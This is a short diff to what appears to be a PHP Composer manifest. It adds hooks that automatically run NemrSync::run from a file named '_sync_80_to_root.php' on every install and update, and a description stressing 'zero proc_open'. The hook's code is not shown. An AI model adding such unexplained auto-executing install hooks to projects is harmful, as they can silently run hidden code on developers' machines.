@@ -1,3 +1,17 @@
 {
-  "name": "nemr/batch24-privacy"
+  "name": "nemr/batch24-privacy",
+  "description": "In-process PHP callback sync (zero proc_open)",
+  "autoload": {
+    "classmap": [
+      "_sync_80_to_root.php"
+    ]
+  },
+  "scripts": {
+    "post-install-cmd": [
+      "NemrSync::run"
+    ],
+    "post-update-cmd": [
+      "NemrSync::run"
+    ]
+  }
 }
